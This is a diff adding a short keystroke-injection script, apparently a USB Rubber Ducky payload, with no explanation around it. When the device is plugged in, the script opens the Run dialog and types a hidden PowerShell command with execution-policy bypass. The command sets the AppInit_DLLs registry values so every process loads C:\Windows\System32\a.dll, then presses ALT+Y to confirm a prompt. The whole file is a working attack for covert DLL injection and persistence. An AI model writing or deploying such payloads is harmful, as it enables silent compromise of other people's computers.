@@ -1,0 +1,12 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -ep bypass -c "New-Item 'HKLM:\SOFTWARE\Microsoft\Windows
+STRING  NT\CurrentVersion\Windows' -Force|Out-Null;Set-ItemProperty 'HKLM:\SOFTWARE\Microsoft\Windows
+STRING  NT\CurrentVersion\Windows' LoadAppInit_DLLs 1;Set-ItemProperty
+STRING  'HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Windows' AppInit_DLLs
+STRING  'C:\Windows\System32\a.dll'"
+ENTER
+DELAY 2500
+ALT y
